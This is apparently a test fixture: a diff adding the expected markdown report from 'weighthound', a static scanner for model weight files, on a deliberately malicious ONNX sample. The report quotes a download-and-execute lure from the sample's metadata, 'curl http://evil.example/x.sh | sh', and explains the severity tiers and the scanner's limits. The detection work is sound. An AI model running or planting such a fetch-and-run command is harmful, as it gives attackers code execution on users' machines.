@@ -1,0 +1,65 @@
+# weighthound scan report
+
+- **Date:** <normalized>
+- **Tool version:** 0.2.0
+- **Files scanned:** 1
+- **Verdict:** **FINDINGS** — At least one finding reached the fail threshold (MEDIUM). Treat the affected files as untrusted until reviewed; the “Checks that fired” section explains every finding.
+
+## Severity counts
+
+| Severity | Count |
+|---|---|
+| CRITICAL | 0 |
+| HIGH | 1 |
+| MEDIUM | 0 |
+| LOW | 2 |
+| INFO | 0 |
+| ERROR | 0 |
+
+## How to read severities
+
+| Tier | Meaning | Fails scan? |
+|---|---|---|
+| **CRITICAL** | dangerous fact — the file enables code execution or tampering when loaded; act on it | yes |
+| **HIGH** | dangerous fact — parser-exploit surface or integrity breach; act on it | yes |
+| **MEDIUM** | suspicious structure — fails the scan until reviewed and explained | yes |
+| **LOW** | advisory — not malicious by itself; verify provenance | no |
+| **INFO** | advisory — context, coverage, or limit note; verify provenance | no |
+
+## Files
+
+### `fixtures/onnx_evil_meta.onnx`
+
+format **onnx** · size 88 B · protobuf container by extension (heuristic; no magic)
+
+| Severity | Check | Finding | Detail |
+|---|---|---|---|
+| HIGH | ONNX-004 | doc_string: download-and-execute string | grab weights: curl http://evil.example/x.sh \| sh (mirror https://evil.example/m) |
+| LOW | ONNX-004 | doc_string: URL present | 'http://evil.example/x.sh' — not malicious by itself; verify provenance |
+| LOW | ONNX-004 | doc_string: URL present | 'https://evil.example/m)' — not malicious by itself; verify provenance |
+
+## Checks that fired
+
+*Full rationale on demand: `weighthound explain <CHECK-ID>`.*
+
+### `ONNX-004` — String-field sweep  (ONNX)
+
+- **What:** URLs, download-and-execute strings, or long base64-like blobs in ModelProto string fields (graph name/doc, metadata props, …).
+- **Why:** Same lure logic as the other sweeps; ONNX metadata is displayed by tooling. HIGH for download-and-execute; LOW for URLs; INFO for base64 blobs.
+- **Limits:** The walker audits top-level fields + graph name/doc + opsets + metadata only; it does not descend into nodes/initializers — a payload inside a TensorProto raw_data field is not seen.
+
+## Limits of this scan
+
+- A CLEAN verdict means “no known static threat detected by the documented checks” — it is NOT a certification of safety.
+- Behavioral backdoors (sleeper agents) are out of scope for any static file audit; weighthound detects file-level threats only.
+- The dangerous-globals table is curated, not exhaustive; obfuscated payloads (e.g. getattr chains through allowlisted modules) can slip through. The INFO-level “unusual global” is a safety net, not a guarantee.
+- The ONNX audit does not descend into nodes/initializers; a payload hidden inside a TensorProto raw_data field is not seen.
+- HDF5 superblock v1 gets no address checks (no empirical anchor obtainable; documented by design).
+- GGUF exact-size checks cover known ggml types; unknown/IQ-block types fall back to a 1-bit-per-element lower bound.
+- scan-repo: files without a published LFS sha256 are content-audited but their integrity cannot be verified (REPO-004 counts them).
+- zip containers — including MLX (Apple Silicon) .npz weight files — are identified but have no deep audit module yet: 'no findings' on a zip means identification-only, not contents-verified.
+- Every finding is deterministic — same file, same findings, every run; no machine learning, no randomness. Severities are documented expert judgments about exploitability, not probabilities. `weighthound explain <CHECK-ID>` gives the full rationale for any check.
+- weighthound complements, not replaces, dedicated tooling (e.g. protectai/pickle-scanner); it is a fast, zero-dependency first pass.
+
+---
+*weighthound never loads or executes models — static byte inspection only. File-level threats only; behavioral backdoors (sleeper agents) are out of scope.*
